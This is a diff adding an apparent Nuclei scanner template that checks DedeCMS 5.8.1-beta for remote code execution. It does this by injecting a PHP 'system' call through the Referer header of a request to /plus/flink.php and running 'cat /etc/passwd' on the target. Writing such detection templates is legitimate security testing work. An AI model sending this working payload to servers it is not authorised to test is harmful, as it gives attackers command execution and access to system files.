@@ -1,0 +1,28 @@
+id: dedecms-rce
+info:
+  name: DedeCMS 5.8.1-beta - Remote Code Execution
+  severity: critical
+  tags:
+  - dedecms
+  - cms
+  - rce
+  - vuln
+requests:
+- raw:
+  - 'GET /plus/flink.php?dopost=save&c=cat%20/etc/passwd HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Referer: <?php "system"($c);die;/*ref
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - root:[x*]:0:0
+  - type: status
+    status:
+    - 200
